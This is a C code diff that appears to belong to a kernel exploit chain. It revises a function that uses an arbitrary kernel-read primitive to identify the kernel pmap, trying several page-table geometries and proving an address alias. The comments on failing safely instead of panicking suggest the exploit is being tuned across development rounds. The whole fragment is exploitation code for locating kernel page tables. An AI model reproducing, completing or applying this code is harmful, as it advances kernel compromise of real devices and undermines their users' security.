@@ -259,27 +259,27 @@ typedef struct ds_pmap_candidate {
     uint64_t bias;
 } ds_pmap_candidate;
 
-/// Test a pmap candidate: choose the geometry (zero-read invariants), then require a
-/// FULL alias proof of `probe_va` (a kernel address). Only a true kernel pmap passes.
+/// Test a pmap candidate: run the FULL alias proof of `probe_va` (a kernel address)
+/// under every geometry the root's page offset permits (round 55 — the kernel pmap's
+/// root can be a full page, for which the selector's first pick, subpage_l1, is the
+/// WRONG read and walks garbage; with the round-55 DRAM-window validation a wrong
+/// geometry fails safely instead of panicking). Only a true kernel pmap passes.
 static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
     uint64_t root_va = ds_read_or_zero(pmap + 0x00);
     if (!ds_kernel_va(root_va)) { return false; }
 
     const ds_geometry *candidates[2] = { &ds_geometry_subpage_l1, &ds_geometry_full_l1 };
-    const ds_geometry *geometry = ds_physmap_select_geometry(candidates, 2, root_va);
-    if (!geometry) { return false; }
-
-    ds_physmap pm = { .root_va = root_va, .bias = bias, .geometry = geometry, .proven = false };
-    uint64_t alias = 0, word = 0;
-    if (!ds_physmap_proven_word(&pm, probe_va, ds_kread64, &alias, &word)) { return false; }
+    const ds_geometry *geometry = NULL;
+    if (!ds_physmap_proven_word_multi(candidates, 2, root_va, bias, probe_va,
+                                      ds_kread64, &geometry)) { return false; }
 
     out->pmap = pmap;
     out->root_va = root_va;
     out->bias = bias;
-    DS_LOG("chain: KERNEL pmap accepted (%s): root %#llx translates %#llx → alias %#llx",
+    DS_LOG("chain: KERNEL pmap accepted (%s): root %#llx translates %#llx",
            geometry->name, (unsigned long long)root_va,
-           (unsigned long long)probe_va, (unsigned long long)alias);
+           (unsigned long long)probe_va);
     return true;
 }
 
